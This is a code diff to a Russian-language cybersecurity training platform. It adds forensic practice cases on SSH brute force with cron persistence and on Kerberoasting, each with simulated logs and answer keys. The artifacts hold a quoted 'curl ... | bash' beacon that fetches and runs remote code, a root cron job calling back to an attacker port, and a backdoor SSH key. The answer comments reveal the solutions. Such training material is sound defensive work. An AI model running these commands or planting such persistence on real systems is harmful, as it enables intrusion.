@@ -115,6 +115,7 @@ export const READY_MADE_PRACTICE_CASES: PracticeCase[] = [
     title: 'ДЕЛО №01: «ПРИЗРАК В CRON» (Linux Privilege Escalation & Backdoor)',
     sectorId: 0,
     difficulty: 'Medium',
+    tracks: ['blue', 'red'],
     targetSystem: 'Ubuntu 22.04 LTS (Хост: prod-db-replica-02)',
     scenario: 'SOC-аналитик зафиксировал подозрительную загрузку процессора на реплике базы данных. Администратор утверждает, что сервер никто не трогал. Необходимо провести криминалистический анализ хоста, выявить точку закрепления злоумышленника, найти вредоносный бинарник и сформировать отчет.',
     artifactsLogs: [
@@ -170,6 +171,7 @@ curl -s http://185.220.101.5:8080/beacon?host=$(hostname) | bash`
     title: 'ДЕЛО №02: «АНАТЕМА В РЕЕСТРЕ» (Windows Persistence & Hidden Service)',
     sectorId: 0,
     difficulty: 'Easy',
+    tracks: ['blue', 'purple'],
     targetSystem: 'Windows Server 2022 Datacenter (Хост: WIN-CORP-AD01)',
     scenario: 'Сотрудник открыл фишинговое резюме кандидата в формате .xlsm с включенными макросами. Через 15 минут в SIEM пришел алерт о создании неизвестной службы. Проведите расследование кустов реестра и журналов безопасности.',
     artifactsLogs: [
@@ -220,6 +222,7 @@ Service Account:  LocalSystem`
     title: 'ДЕЛО №03: «ТЕНЬ В ACCESS.LOG» (Web SQLi & Webshell)',
     sectorId: 1,
     difficulty: 'Medium',
+    tracks: ['red', 'purple'],
     targetSystem: 'Ubuntu 22.04 LTS / Nginx 1.24 + PHP-FPM (Хост: WEB-PROD-02)',
     scenario: 'Мониторинг зафиксировал аномальную нагрузку на базу данных интернет-магазина и подозрительные ответы 200 OK из каталога загрузок на сервере WEB-PROD-02. Проанализируйте журналы Nginx и PHP-FPM, чтобы восстановить цепочку атаки от SQL-инъекции до загрузки веб-шелла.',
     artifactsLogs: [
@@ -277,6 +280,7 @@ Service Account:  LocalSystem`
     title: 'ДЕЛО №04: «ПИСЬМО ИЗ БУХГАЛТЕРИИ» (Phishing Headers & Sysmon PowerShell)',
     sectorId: 2,
     difficulty: 'Medium',
+    tracks: ['blue', 'purple'],
     targetSystem: 'Windows 11 Enterprise + Sysmon (Хост: FIN-WS-14)',
     scenario: 'Сотрудник финансового отдела на рабочей станции FIN-WS-14 открыл документ из письма якобы от внутренней бухгалтерии. Спустя несколько секунд Sysmon зафиксировал запуск скрытого PowerShell и исходящее соединение с неизвестным внешним доменом. Проведите триаж заголовков письма и телеметрии Sysmon.',
     artifactsLogs: [
@@ -331,6 +335,134 @@ DestinationPort: 443`
         description: 'К какому внешнему домену (C2 / серверу полезной нагрузки) обратился процесс powershell.exe по порту 443?',
         expectedHash: hashWithSalt('cdn-update-sync.ru'), // cdn-update-sync.ru
         hint: 'Изучите событие Sysmon EventID 3 (поле DestinationHostname).'
+      }
+    ]
+  },
+  {
+    id: 'case_ssh_cron_persistence',
+    title: 'ДЕЛО №05: «СКРЫТЫЙ КЛЮЧ В CRON» (SSH Brute-Force & Cron Persistence)',
+    sectorId: 2,
+    difficulty: 'Medium',
+    tracks: ['blue', 'red'],
+    targetSystem: 'Debian 12 Bookworm (Хост: prod-bastion-01)',
+    scenario: 'Мониторинг бастион-хоста prod-bastion-01 зафиксировал серию неудачных попыток входа по SSH, за которой последовала успешная авторизация сервисной учетной записи и нештатная исходящая активность каждые 5 минут. Изучите журналы auth.log, SSH-ключи и задания cron для выявления вектора компрометации и точки закрепления.',
+    artifactsLogs: [
+      {
+        filename: '/var/log/auth.log',
+        content: `Oct 28 02:14:01 prod-bastion-01 sshd[8102]: Failed password for deploy_bot from 198.51.100.64 port 51904 ssh2
+Oct 28 02:14:05 prod-bastion-01 sshd[8102]: message repeated 14 times: [ Failed password for deploy_bot from 198.51.100.64 port 51904 ssh2 ]
+Oct 28 02:14:19 prod-bastion-01 sshd[8119]: Accepted password for deploy_bot from 198.51.100.64 port 51922 ssh2
+Oct 28 02:14:19 prod-bastion-01 sshd[8119]: pam_unix(sshd:session): session opened for user deploy_bot(uid=1008) by (uid=0)
+Oct 28 02:15:02 prod-bastion-01 sudo[8140]: deploy_bot : TTY=pts/1 ; PWD=/home/deploy_bot ; USER=root ; COMMAND=/bin/sh`
+      },
+      {
+        filename: '/home/deploy_bot/.ssh/authorized_keys',
+        content: `ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIBuildDeployKey01 ci-runner@internal.corp
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMk9xAttackBackdoorKey ops-recovery@198.51.100.64`
+      },
+      {
+        filename: '/etc/cron.d/sys-telemetry',
+        content: `# Added at Oct 28 02:15:44
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+*/5 * * * * root /var/tmp/.metric_sync 198.51.100.64:4444 >/dev/null 2>&1`
+      }
+    ],
+    tasks: [
+      {
+        id: 'task_c5_1',
+        description: 'Укажите внешний IP-адрес атакующего, с которого выполнялся перебор и вход по SSH.',
+        expectedHash: hashWithSalt('198.51.100.64'), // 198.51.100.64
+        hint: 'Проверьте строки Failed password и Accepted password в /var/log/auth.log.'
+      },
+      {
+        id: 'task_c5_2',
+        description: 'Какая учетная запись была скомпрометирована при входе по SSH?',
+        expectedHash: hashWithSalt('deploy_bot'), // deploy_bot
+        hint: 'Имя пользователя указано после "Accepted password for" в /var/log/auth.log.'
+      },
+      {
+        id: 'task_c5_3',
+        description: 'Укажите путь к файлу cron-задания, созданному для закрепления в системе.',
+        expectedHash: hashWithSalt('/etc/cron.d/sys-telemetry'), // /etc/cron.d/sys-telemetry
+        acceptedHashes: [
+          hashWithSalt('/etc/cron.d/sys-telemetry'),
+          hashWithSalt('sys-telemetry')
+        ],
+        hint: 'Изучите заголовок третьего артефакта в каталоге /etc/cron.d/.'
+      }
+    ]
+  },
+  {
+    id: 'case_ad_kerberoasting',
+    title: 'ДЕЛО №06: «БИЛЕТ НА RC4» (Active Directory Kerberoasting — Event ID 4769)',
+    sectorId: 2,
+    difficulty: 'Hard',
+    tracks: ['red', 'blue'],
+    targetSystem: 'Windows Server 2022 Domain Controller (Хост: DC01.CORP.LOCAL)',
+    scenario: 'Контроллер домена DC01.CORP.LOCAL зафиксировал всплеск запросов сервисных билетов Kerberos (TGS) с устаревшим алгоритмом шифрования со стороны рабочей станции сотрудника. Проанализируйте журналы безопасности Active Directory, чтобы выявить источник атаки Kerberoasting, целевой SPN и тип шифрования билета.',
+    artifactsLogs: [
+      {
+        filename: 'Security_EventLog_4624_4672.txt',
+        content: `Log Name:      Security
+Event ID:      4624
+TimeCreated:   2026-10-28T04:11:08Z
+SubjectUserName: -
+TargetUserName:  j.miller@CORP.LOCAL
+LogonType:       3
+IpAddress:       10.20.15.42
+WorkstationName: WS-DEV-15
+
+Log Name:      Security
+Event ID:      4672
+TimeCreated:   2026-10-28T04:18:45Z
+SubjectUserName: svc_mssql
+SubjectDomainName: CORP
+PrivilegeList:   SeDebugPrivilege SeImpersonatePrivilege`
+      },
+      {
+        filename: 'Security_EventLog_4769_Kerberos.txt',
+        content: `Log Name:      Security
+Source:        Microsoft-Windows-Security-Auditing
+Event ID:      4769
+TimeCreated:   2026-10-28T04:12:31Z
+Task Category: Kerberos Service Ticket Operations
+AccountName:   j.miller@CORP.LOCAL
+ServiceName:   MSSQLSvc/sql01.corp.local:1433
+TargetAccount: svc_mssql
+ClientAddress: ::ffff:10.20.15.42
+TicketOptions: 0x40810000
+TicketEncryptionType: 0x17
+Status:        0x0`
+      }
+    ],
+    tasks: [
+      {
+        id: 'task_c6_1',
+        description: 'Укажите IP-адрес рабочей станции, с которой выполнялся запрос сервисного билета Kerberos (TGS).',
+        expectedHash: hashWithSalt('10.20.15.42'), // 10.20.15.42
+        hint: 'Проверьте поле IpAddress в событии 4624 и ClientAddress в событии 4769.'
+      },
+      {
+        id: 'task_c6_2',
+        description: 'Укажите целевой SPN (ServiceName) или сервисную учетную запись, атакованную методом Kerberoasting.',
+        expectedHash: hashWithSalt('MSSQLSvc/sql01.corp.local:1433'), // MSSQLSvc/sql01.corp.local:1433
+        acceptedHashes: [
+          hashWithSalt('MSSQLSvc/sql01.corp.local:1433'),
+          hashWithSalt('svc_mssql')
+        ],
+        hint: 'Посмотрите поля ServiceName и TargetAccount в журнале Event ID 4769.'
+      },
+      {
+        id: 'task_c6_3',
+        description: 'Какой шестнадцатеричный код типа шифрования билета (TicketEncryptionType / RC4-HMAC) указывает на Kerberoasting?',
+        expectedHash: hashWithSalt('0x17'), // 0x17
+        acceptedHashes: [
+          hashWithSalt('0x17'),
+          hashWithSalt('rc4'),
+          hashWithSalt('rc4-hmac')
+        ],
+        hint: 'Изучите поле TicketEncryptionType в событии 4769.'
       }
     ]
   }
